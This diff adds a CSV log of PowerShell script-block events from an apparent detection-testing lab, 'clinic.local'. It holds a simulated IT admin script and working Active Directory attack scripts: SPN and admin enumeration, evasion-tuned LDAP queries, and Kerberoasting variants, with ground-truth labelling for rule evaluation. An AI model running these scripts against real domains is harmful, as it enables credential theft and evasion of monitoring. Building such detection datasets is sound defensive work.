@@ -1,0 +1,388 @@
+"@timestamp","source.ip","winlog.user.name","winlog.event_data.SubjectUserName","winlog.event_data.TargetUserName","winlog.event_data.ServiceName","winlog.event_data.server_principal_name","event.code","winlog.computer_name","winlog.event_data.TicketEncryptionType","process.command_line","powershell.file.script_block_text","winlog.event_data.SearchFilter","winlog.event_data.action_id","winlog.event_data.object_name","winlog.event_data.statement","winlog.event_data.param1"
+"2026-12-29T13:31:02.143+00:00","-","IT_Admin01","-","-","-","-",4104,"WS01.clinic.local","-","-","<#
+.SYNOPSIS
+    Invoke-ITAdminActivity_1644_4724.ps1
+    Mô phỏng hoạt động quản trị hợp lệ của IT phòng khám (2-3 người kiêm nhiệm):
+    1. Truy vấn LDAP thuộc tính nhạy cảm hợp lệ (rà SPN, adminCount) để kiểm kê, vá bảo mật.
+       -> Sinh Event 1644 có servicePrincipalName/adminCount trong SearchFilter.
+    2. Reset mật khẩu cho nhân viên quên mật khẩu (-> Event 4724 trên DC).
+.DESCRIPTION
+    1644 của IT_Admin khớp SC1-V4 và không thuộc whitelist nên là FP có chủ đích (docs/METHODOLOGY.md mục 5 và 6).
+.NOTES
+    Tham số tự quyết (tác giả chọn): số lần truy vấn, số lần reset, tài khoản IT.
+    Yêu cầu: chạy dưới 1 tài khoản có quyền reset mật khẩu (GRP_IT_Admin hoặc CLINIC\Administrator).
+    Chạy từ WS01, cùng máy với HIS client. Reset lỗi thì script in lỗi và đếm số lần thành công, phần 1644 vẫn chạy.
+#>
+
+param(
+    [string]$AdminUser   = ""IT_Admin01"",         # tài khoản IT thuộc GRP_IT_Admin (sửa theo lab)
+    [string]$DomainName  = ""clinic.local"",
+    [int]$QueryRounds    = 3,                      # số vòng truy vấn LDAP nhạy cảm
+    [int]$ResetCount     = 2,                      # số lần reset mật khẩu nhân viên
+    [int]$Seed           = 20225135
+)
+
+$ErrorActionPreference = ""SilentlyContinue""
+$rng = [System.Random]::new($Seed)
+Write-Host ""[*] Mo phong hoat dong quan tri IT hop le (1644 nhay cam + 4724)..."" -ForegroundColor Cyan
+Write-Host ""    -> Danh tinh IT = $AdminUser (khong phai SVC_HIS_Sync) -> 1644 nhay cam nam ngoai whitelist SC1-V4."" -ForegroundColor Gray
+if ($env:USERNAME -and $AdminUser -and ($env:USERNAME -notlike ""*$AdminUser*"")) {
+    Write-Warning ""Script dang chay duoi '$env:USERNAME', khong phai $AdminUser. 1644 se mang danh tinh '$env:USERNAME'. Chay qua Invoke-ClinicNoiseSoak de co dung danh tinh IT_Admin01.""
+}
+
+# 1. Truy vấn LDAP thuộc tính nhạy cảm.
+for ($r = 1; $r -le $QueryRounds; $r++) {
+    # 1a. Rà soát tài khoản có SPN.
+    $s1 = [adsisearcher]""(&(objectCategory=user)(servicePrincipalName=*))""
+    $s1.PageSize = 10
+    $res = $s1.FindAll(); $null = $res.Count; $res.Dispose()   # đọc kết quả thì truy vấn mới được gửi tới DC
+    Write-Host ""   [vong $r] Ra soat tai khoan co servicePrincipalName (1644, selection_sensitive)."" -ForegroundColor Yellow
+
+    # 1b. Rà soát tài khoản quyền cao (adminCount=1).
+    $s2 = [adsisearcher]""(&(objectCategory=user)(adminCount=1))""
+    $s2.PageSize = 10
+    $res = $s2.FindAll(); $null = $res.Count; $res.Dispose()
+    Write-Host ""   [vong $r] Ra soat tai khoan adminCount=1 (1644, selection_sensitive)."" -ForegroundColor Yellow
+
+    Start-Sleep -Milliseconds $rng.Next(1000, 3000)
+}
+
+# 2. Reset mật khẩu nhân viên -> Event 4724 trên DC. Dùng Set-ADAccountPassword nếu có module AD; nếu không, dùng net user.
+$okCount = 0
+$targets = @(""YT_YTa005"",""LT_LeTan003"",""BS_BacSi012"") | Select-Object -First $ResetCount
+foreach ($t in $targets) {
+    $newPass = ConvertTo-SecureString ""ResetTemp@2026!"" -AsPlainText -Force
+    try {
+        if (Get-Command Set-ADAccountPassword -ErrorAction SilentlyContinue) {
+            Set-ADAccountPassword -Identity $t -Reset -NewPassword $newPass -ErrorAction Stop
+        } else {
+            $out = net user $t ""ResetTemp@2026!"" /domain 2>&1
+            if ($LASTEXITCODE -ne 0) { throw ""net user tra ma $LASTEXITCODE - $out"" }
+        }
+        $okCount++
+        Write-Host ""   Reset mat khau cho $DomainName\$t (Event 4724 - IT ho tro nhan vien quen mat khau)."" -ForegroundColor Green
+    } catch {
+        # Ghi ra stdout để vào log của Invoke-ClinicNoiseSoak (driver chỉ chuyển hướng stdout)
+        Write-Host ""   [LOI] Khong reset duoc mat khau cho ${t}: $($_.Exception.Message)"" -ForegroundColor Red
+    }
+    Start-Sleep -Milliseconds $rng.Next(800, 2000)
+}
+
+Write-Host ""`n[+] Hoan tat mo phong hoat dong quan tri IT hop le. Reset thanh cong $okCount/$($targets.Count) tai khoan."" -ForegroundColor Cyan","-","-","-","-","-"
+"2026-12-29T15:14:04.569+00:00","-","BS_BacSi001","-","-","-","-",4104,"WS01.clinic.local","-","-",".\sharphound_setspn_default.ps1","-","-","-","-","-"
+"2026-12-29T15:14:04.577+00:00","-","BS_BacSi001","-","-","-","-",4104,"WS01.clinic.local","-","-","<#
+.SYNOPSIS
+    sharphound_setspn_default.ps1
+    Kich ban 1A (DEFAULT / loud): do quet Active Directory bang chu ky cong cu mac dinh
+    de luat V1 (SC1-V1) bat.
+.DESCRIPTION
+    Cach 1 (mac dinh): setspn.exe -Q */* (native RSAT, khong tool ngoai) -> SC1-V1 bat chuoi nay.
+    Cach 2 (tuy chon): SharpHound.exe - binary ngoai (SpecterOps), khong co trong repo, tu dat vao C:\Tools.
+.NOTES
+    Lab co lap. MITRE: T1087.002, T1069.002, T1018.
+    Provenance SC1-V1 va cach lay SharpHound: xem docs/PROVENANCE_detection_rules.md.
+#>
+
+$ErrorActionPreference = ""SilentlyContinue""
+
+$GtFile = ""C:\ground_truth.csv""
+if (-not (Test-Path $GtFile)) { ""timestamp,scenario,phase"" | Set-Content -Path $GtFile -Encoding UTF8 }
+
+Write-Host ""[*] [SC1-1A DEFAULT] Do quet AD bang chu ky mac dinh (muc tieu: V1 bat trung)."" -ForegroundColor Cyan
+
+# --- Dieu kien tien quyet: setspn.exe (06_WS01_Stage2_InitWorkstation.ps1 da cai) ---
+# Khong cai trong script nay: thoi gian cai se lot vao cua so ground truth SC1-1A. Thieu setspn thi dung, khong ghi moc.
+if (-not (Get-Command setspn.exe -ErrorAction SilentlyContinue)) {
+    throw ""Khong tim thay setspn.exe tren WS01. Chay lai 06_WS01_Stage2_InitWorkstation.ps1 de cai RSAT AD DS tools truoc khi chay kich ban nay.""
+}
+
+# Ghi moc ground truth ra CSV de gan nhan .evtx (chi sau khi da chac chan co setspn).
+""$(Get-Date -Format 'o'),SC1-1A,START"" | Add-Content -Path $GtFile
+Write-Host ""    bat dau (ghi lai lam ground truth): $(Get-Date -Format 'o')"" -ForegroundColor Yellow
+
+# --- Cach 1 (mac dinh): setspn native ---
+Write-Host ""[1] setspn -Q */* (liet ke SPN toan rung) -> chu ky SC1-V1 bat."" -ForegroundColor Gray
+setspn.exe -T clinic.local -Q */* | Out-Null
+
+# Liet ke them nhom dac quyen (T1069.002), khong phai chu ky cua V1
+net group ""Domain Admins"" /domain | Out-Null
+
+# --- Cach 2 (tuy chon): SharpHound.exe neu ban da tu dat vao C:\Tools (docs/PROVENANCE_detection_rules.md muc 4) ---
+$SharpHound = ""C:\Tools\SharpHound.exe""
+if (Test-Path $SharpHound) {
+    Write-Host ""[2] Phat hien SharpHound.exe -> chay thu thap BloodHound day du."" -ForegroundColor Gray
+    & $SharpHound --CollectionMethods All --Domain clinic.local --OutputDirectory C:\Tools | Out-Null
+} else {
+    Write-Host ""[i] Khong co C:\Tools\SharpHound.exe -> bo qua, chi dua vao setspn (du cho SC1-V1)."" -ForegroundColor Gray
+}
+
+""$(Get-Date -Format 'o'),SC1-1A,END"" | Add-Content -Path $GtFile
+
+Write-Host ""    ket thuc: $(Get-Date -Format 'o')"" -ForegroundColor Yellow
+Write-Host ""[+] [SC1-1A] Xong. Kiem tra WS01 -> Sysmon Event ID 1 co ban ghi setspn.exe (va SharpHound.exe neu chay)."" -ForegroundColor Green","-","-","-","-","-"
+"2026-12-29T15:14:20.836+00:00","-","BS_BacSi001","-","-","-","-",4104,"WS01.clinic.local","-","-","<#
+.SYNOPSIS
+    evasion_adsi_low_and_slow_spn.ps1
+    Kich ban 1B (evasion): do quet AD ""low and slow"" bang ADSI (.NET) co san trong PowerShell.
+    Khong co chu ky tool nen vuot qua V1. Sinh Event ID 1644 tren DC01 (Directory Service log).
+.NOTES
+    Lab co lap. MITRE: T1087.002, T1018, T1069.002.
+    Event 1644 chi sinh khi da nap Enable-LDAP-1644-Diagnostics.reg tren DC01.
+    4104 ghi ca comment: khong viet ten cong cu tan cong trong file nay, neu khong EP-PS-4104 khop vi chu thich.
+#>
+
+param(
+    [int]$QueryCount = 8,
+    [int]$MinDelaySeconds = 20,
+    [int]$MaxDelaySeconds = 60,
+    [int]$Seed = 20225135            # seed_2 truyen -Seed 20260002 (guide muc 6)
+)
+
+$ErrorActionPreference = ""Stop""    # truy van LDAP loi thi dung ngay, khong ghi ground truth
+$rng = [System.Random]::new($Seed)
+
+# Ghi moc ground truth ra CSV de gan nhan .evtx
+$GtFile = ""C:\ground_truth.csv""
+if (-not (Test-Path $GtFile)) { ""timestamp,scenario,phase"" | Set-Content -Path $GtFile -Encoding UTF8 }
+$start = Get-Date   # chi ghi vao file khi moi truy van da chay xong
+
+Write-Host ""[*] [SC1-1B EVASION] Do quet ADSI low-and-slow (muc tieu: vuot qua V1, sinh 1644)."" -ForegroundColor Cyan
+Write-Host ""    bat dau: $(Get-Date -Format 'o')"" -ForegroundColor Yellow
+
+# Cac bo loc LDAP nhay cam: tim SPN dich vu, tai khoan admin, mat khau de lo trong Description.
+$Filters = @(
+    ""(&(objectCategory=user)(servicePrincipalName=*MSSQL*))"",   # tim tai khoan SQL co SPN -> Kerberoast
+    ""(&(objectCategory=user)(servicePrincipalName=*))"",         # moi tai khoan co SPN
+    ""(&(objectCategory=user)(adminCount=1))"",                   # tai khoan duoc AdminSDHolder bao ve
+    ""(&(objectCategory=user)(description=*Pass*))"",             # lab khong de mat khau o day, truy van van sinh 1644
+    ""(&(objectCategory=computer)(operatingSystem=*Server*))""    # tim may chu; V2 bat, V4 khong (docs/METHODOLOGY.md muc 6)
+)
+
+for ($i = 1; $i -le $QueryCount; $i++) {
+    $filter = $Filters[($i - 1) % $Filters.Count]
+    $searcher = [adsisearcher]$filter
+    $searcher.PageSize  = 1          # tra ve it, cham, giong truy van le hop le
+    $searcher.SizeLimit = 5
+    # FindAll() chua gui truy van; phai duyet ket qua thi LDAP search moi toi DC -> moi co 1644.
+    # Dung foreach, khong dung .Count: PowerShell nuot loi khi doc thuoc tinh nen khong biet truy van hong.
+    $results = $searcher.FindAll()
+    $n = 0; foreach ($r in $results) { $n++ }
+    $results.Dispose()
+    Write-Host ""[$i/$QueryCount] Truy van ADSI: $filter -> $n ket qua"" -ForegroundColor Gray
+
+    # Do tre lon (low and slow) de nam duoi nguong N cua SC1-V3 khi nen im (docs/METHODOLOGY.md muc 8)
+    if ($i -lt $QueryCount) { Start-Sleep -Seconds $rng.Next($MinDelaySeconds, $MaxDelaySeconds) }   # khong cho sau truy van cuoi de moc END sat truy van
+}
+
+$end = Get-Date
+""$($start.ToString('o')),SC1-1B,START"" | Add-Content -Path $GtFile
+""$($end.ToString('o')),SC1-1B,END""     | Add-Content -Path $GtFile
+
+Write-Host ""    ket thuc: $(Get-Date -Format 'o')"" -ForegroundColor Yellow
+Write-Host ""[+] [SC1-1B] Xong. Kiem tra DC01 -> Directory Service log -> Event ID 1644."" -ForegroundColor Green","-","-","-","-","-"
+"2026-12-29T15:24:36.429+00:00","-","BS_BacSi001","-","-","-","-",4104,"WS01.clinic.local","-","-","<#
+.SYNOPSIS
+    burst_adsi_fast_spn_enum.ps1
+    Kich ban 1C (burst): do quet AD tan suat cao bang ADSI (.NET) co san trong PowerShell.
+    Khong co chu ky tool nen vuot qua V1 (giong 1B), nhung 80 truy van trong < 1 phut nen vuot nguong cua SC1-V3.
+.NOTES
+    Lab co lap. MITRE: T1087.002, T1018, T1069.002.
+    Event 1644 chi sinh khi da nap Enable-LDAP-1644-Diagnostics.reg tren DC01.
+    4104 ghi ca comment: khong viet ten cong cu tan cong trong file nay, neu khong EP-PS-4104 khop vi chu thich.
+#>
+
+param(
+    [int]$QueryCount = 80,          # du lon de vuot nguong auto cua SC1-V3
+    [int]$MinDelayMs = 150,         # nhip nhanh (ms): 80 truy van trong khoang 12-40 giay
+    [int]$MaxDelayMs = 500,
+    [int]$Seed = 20225135           # seed_2 truyen -Seed 20260002 (guide muc 6)
+)
+
+$ErrorActionPreference = ""Stop""    # truy van LDAP loi thi dung ngay, khong ghi ground truth
+$rng = [System.Random]::new($Seed)
+
+# Ghi moc ground truth ra CSV de gan nhan .evtx
+$GtFile = ""C:\ground_truth.csv""
+if (-not (Test-Path $GtFile)) { ""timestamp,scenario,phase"" | Set-Content -Path $GtFile -Encoding UTF8 }
+$start = Get-Date   # chi ghi vao file khi moi truy van da chay xong
+
+Write-Host ""[*] [SC1-1C BURST] Do quet ADSI tan suat cao (muc tieu: vuot V1 lan vuot nguong SC1-V3, sinh 1644)."" -ForegroundColor Cyan
+Write-Host ""    bat dau: $(Get-Date -Format 'o')"" -ForegroundColor Yellow
+
+# Cung 5 bo loc nhu 1B, chay xoay vong. Bo loc operatingSystem chi V2 bat, V4 khong: 1/8 truy van o 1B, 16/80 (1/5) o 1C
+# (docs/METHODOLOGY.md muc 6).
+$Filters = @(
+    ""(&(objectCategory=user)(servicePrincipalName=*MSSQL*))"",
+    ""(&(objectCategory=user)(servicePrincipalName=*))"",
+    ""(&(objectCategory=user)(adminCount=1))"",
+    ""(&(objectCategory=user)(description=*Pass*))"",
+    ""(&(objectCategory=computer)(operatingSystem=*Server*))""
+)
+
+for ($i = 1; $i -le $QueryCount; $i++) {
+    $filter = $Filters[($i - 1) % $Filters.Count]
+    $searcher = [adsisearcher]$filter
+    $searcher.PageSize  = 1
+    $searcher.SizeLimit = 5
+    $results = $searcher.FindAll()
+    foreach ($r in $results) { }     # phai duyet ket qua thi LDAP search moi toi DC -> moi co 1644
+    $results.Dispose()
+    if ($i % 10 -eq 0) { Write-Host ""[$i/$QueryCount] ... dang burst ADSI (1644)"" -ForegroundColor Gray }
+
+    # Do tre nho (burst) de vuot nguong tan suat cua V3.
+    Start-Sleep -Milliseconds $rng.Next($MinDelayMs, $MaxDelayMs)
+}
+
+$end = Get-Date
+""$($start.ToString('o')),SC1-1C,START"" | Add-Content -Path $GtFile
+""$($end.ToString('o')),SC1-1C,END""     | Add-Content -Path $GtFile
+
+Write-Host ""    ket thuc: $(Get-Date -Format 'o')"" -ForegroundColor Yellow
+Write-Host ""[+] [SC1-1C] Xong. Kiem tra DC01 -> Directory Service log -> Event ID 1644 (cum day trong < 1 phut)."" -ForegroundColor Green","-","-","-","-","-"
+"2026-12-29T15:27:12.958+00:00","-","BS_BacSi001","-","-","-","-",4104,"WS01.clinic.local","-","-","<#
+.SYNOPSIS
+    attack_rc4_downgrade_0x17.ps1
+    Kich ban 2A (DEFAULT / loud): Kerberoasting lay ve RC4-HMAC (0x17) nham vao tai khoan dich vu
+    legacy chi ho tro RC4 (SVC_LIS_Lab, SPN HTTP/lis.clinic.local). Sinh Event ID 4769 voi
+    TicketEncryptionType = 0x17 -> V1 (SC2-V1) bat.
+.NOTES
+    Lab co lap. MITRE: T1558.003. Chay trong ngu canh tai khoan da chiem (vi du BS_BacSi001 @ WS01).
+    KDC cap ve 0x17 ke ca khi xin bang .NET native. Cau hinh RC4-only: Import-ClinicADUsers.ps1 muc 4.4.
+#>
+
+$ErrorActionPreference = ""SilentlyContinue""
+$Spn = ""HTTP/lis.clinic.local""   # SVC_LIS_Lab - tai khoan legacy chi RC4
+
+Write-Host ""[*] [SC2-2A DEFAULT] Kerberoast lay ve RC4 0x17 nham $Spn (tai khoan legacy chi RC4; muc tieu: V1 bat trung)."" -ForegroundColor Cyan
+Write-Host ""    bat dau: $(Get-Date -Format 'o')"" -ForegroundColor Yellow
+
+# Ghi moc ground truth ra CSV de gan nhan .evtx
+$GtFile = ""C:\ground_truth.csv""
+if (-not (Test-Path $GtFile)) { ""timestamp,scenario,phase"" | Set-Content -Path $GtFile -Encoding UTF8 }
+$start = Get-Date   # chi ghi vao file khi da xin duoc ve
+
+# Xin ve TGS bang .NET native.
+Add-Type -AssemblyName System.IdentityModel
+klist purge | Out-Null   # xoa ve cu de chac chan sinh TGS-REQ moi (4769)
+try {
+    $token = New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList $Spn
+    Write-Host ""    Da xin duoc ve TGS cho $Spn (du kien 0x17 RC4). Token Id: $($token.Id)"" -ForegroundColor Gray
+} catch {
+    throw ""Khong xin duoc ve cho $Spn, khong ghi ground truth. Kiem SPN da gan cho SVC_LIS_Lab chua (Import-ClinicADUsers.ps1 muc 2.1b/4.4). Loi: $($_.Exception.Message)""
+}
+$end = Get-Date
+
+""$($start.ToString('o')),SC2-2A,START"" | Add-Content -Path $GtFile
+""$($end.ToString('o')),SC2-2A,END""     | Add-Content -Path $GtFile
+
+Write-Host ""    ket thuc: $(Get-Date -Format 'o')"" -ForegroundColor Yellow
+Write-Host ""[+] [SC2-2A] Xong. Kiem tra DC01 -> Security log -> Event ID 4769, ServiceName SVC_LIS_Lab, TicketEncryptionType 0x17."" -ForegroundColor Green","-","-","-","-","-"
+"2026-12-29T15:38:13.168+00:00","-","BS_BacSi001","-","-","-","-",4104,"WS01.clinic.local","-","-","<#
+.SYNOPSIS
+    evasion_aes256_opsec_0x12.ps1
+    Kich ban 2B (evasion): Kerberoasting OpSec xin ve AES256 (0x12) nham vao SVC_HIS_Database.
+    V1 chi loc TicketEncryptionType = 0x17 nen bo lot ve 0x12.
+.NOTES
+    Lab co lap. MITRE: T1558.003.
+    Xin ve bang .NET native; KDC cap AES256 mac dinh vi tai khoan ho tro AES. Nguon: docs/PROVENANCE_detection_rules.md.
+#>
+
+param(
+    [string]$Spn = ""MSSQLSvc/SRV02.clinic.local:1433""
+)
+
+$ErrorActionPreference = ""SilentlyContinue""
+
+# Ghi moc ground truth ra CSV de gan nhan .evtx 
+$GtFile = ""C:\ground_truth.csv""
+if (-not (Test-Path $GtFile)) { ""timestamp,scenario,phase"" | Set-Content -Path $GtFile -Encoding UTF8 }
+$start = Get-Date   # chi ghi vao file khi da xin duoc ve
+
+Write-Host ""[*] [SC2-2B EVASION] Kerberoast OpSec xin ve AES256 0x12 nham $Spn (muc tieu: vuot qua V1)."" -ForegroundColor Cyan
+Write-Host ""    bat dau: $(Get-Date -Format 'o')"" -ForegroundColor Yellow
+
+Add-Type -AssemblyName System.IdentityModel
+klist purge | Out-Null    # con ve cu trong cache thi khong co TGS-REQ moi -> khong co 4769
+try {
+    # Xin ve TGS cho SPN.
+    $token = New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList $Spn
+    Write-Host ""    Da xin duoc ve TGS cho $Spn (du kien 0x12 AES256). Token Id: $($token.Id)"" -ForegroundColor Gray
+}
+catch {
+    throw ""Khong xin duoc ve, khong ghi ground truth. Kiem tra SPN $Spn da gan dung tai khoan chua (guide muc 5). Loi: $($_.Exception.Message)""
+}
+$end = Get-Date
+
+# Chi sinh 4769 de kiem thu luat, khong export ve de crack
+
+""$($start.ToString('o')),SC2-2B,START"" | Add-Content -Path $GtFile
+""$($end.ToString('o')),SC2-2B,END""     | Add-Content -Path $GtFile
+
+Write-Host ""    ket thuc: $(Get-Date -Format 'o')"" -ForegroundColor Yellow
+Write-Host ""[+] [SC2-2B] Xong. Kiem tra DC01 -> Security log -> Event ID 4769, TicketEncryptionType 0x12."" -ForegroundColor Green","-","-","-","-","-"
+"2026-12-29T15:49:13.367+00:00","-","BS_BacSi001","-","-","-","-",4104,"WS01.clinic.local","-","-","<#
+.SYNOPSIS
+    attack_kerberoast_sweep_multi_spn.ps1
+    Kich ban 2D (sweep): Kerberoasting quet nhieu SPN - 1 tai khoan bi chiem (vi du BS_BacSi001) xin ve TGS
+    cho tat ca tai khoan dich vu co SPN trong mien, trong mot cua so ngan.
+.NOTES
+    Lab co lap. MITRE: T1558.003.
+    Mot client xin nhieu SPN trong mot cua so la tin hieu cua SC2-V3; HIS hop le chi xin 1 SPN.
+    Dich: SVC_PACS_Imaging, SVC_HIS_Report, SVC_Backup_SQL, SVC_HIS_Database. Khong gom SVC_LIS_Lab (ly do: README.md cung thu muc).
+    Moi SPN sinh 1 Event 4769 tren DC01 (ServiceName = tai khoan dich vu, TargetUserName = client dang xin).
+#>
+
+param(
+    # Nen truyen tay. Khong truyen thi script quet SPN qua LDAP: sinh them 1644 ngoai cua so SC1 (thanh FP gia cua SC1-V4)
+    #   va ket qua co ca krbtgt.
+    [string[]]$Spns = @()
+)
+
+$ErrorActionPreference = ""SilentlyContinue""
+
+$GtFile = ""C:\ground_truth.csv""
+if (-not (Test-Path $GtFile)) { ""timestamp,scenario,phase"" | Set-Content -Path $GtFile -Encoding UTF8 }
+
+# 1. Liet ke SPN: tim moi tai khoan user co SPN.
+if (-not $Spns -or $Spns.Count -eq 0) {
+    $searcher = [adsisearcher]""(&(objectCategory=user)(servicePrincipalName=*))""
+    $searcher.PageSize = 200
+    $null = $searcher.PropertiesToLoad.Add(""serviceprincipalname"")
+    $found = @()
+    foreach ($r in $searcher.FindAll()) {
+        foreach ($spn in $r.Properties[""serviceprincipalname""]) { $found += [string]$spn }
+    }
+    $Spns = $found | Sort-Object -Unique
+}
+
+if (-not $Spns -or $Spns.Count -eq 0) {
+    Write-Warning ""Khong tim duoc SPN nao. Kiem quyen doc LDAP, hoac truyen tay -Spns. Khong xin ve.""
+    return
+}
+
+$start = Get-Date   # chi ghi vao file khi da xin du ve
+Write-Host ""[*] [SC2-2D SWEEP] Kerberoast quet $($Spns.Count) SPN tu tai khoan hien tai."" -ForegroundColor Cyan
+Write-Host ""    bat dau: $(Get-Date -Format 'o')"" -ForegroundColor Yellow
+
+Add-Type -AssemblyName System.IdentityModel
+klist purge | Out-Null   # xoa ve cu de moi SPN deu sinh TGS-REQ moi (4769)
+$failed = @()
+foreach ($spn in $Spns) {
+    try {
+        $token = New-Object System.IdentityModel.Tokens.KerberosRequestorSecurityToken -ArgumentList $spn
+        Write-Host ""    + Xin ve TGS cho $spn"" -ForegroundColor Gray
+    } catch {
+        $failed += $spn
+        Write-Host ""    - Khong xin duoc ve cho $spn"" -ForegroundColor Red
+    }
+    Start-Sleep -Milliseconds 300   # giu nhip, van nam gon trong 1 cua so V3
+}
+
+$end = Get-Date
+if ($failed) {
+    throw ""Khong xin duoc ve cho $($failed.Count)/$($Spns.Count) SPN ($($failed -join ', ')), khong ghi ground truth. Sua SPN, reset (guide muc 7.4) roi thu lai.""
+}
+""$($start.ToString('o')),SC2-2D,START"" | Add-Content -Path $GtFile
+""$($end.ToString('o')),SC2-2D,END""     | Add-Content -Path $GtFile
+Write-Host ""    ket thuc: $(Get-Date -Format 'o')"" -ForegroundColor Yellow
+Write-Host ""[+] [SC2-2D] Xong. DC01 -> Security -> nhieu Event 4769 cung TargetUserName, ServiceName khac nhau (= sweep)."" -ForegroundColor Green","-","-","-","-","-"
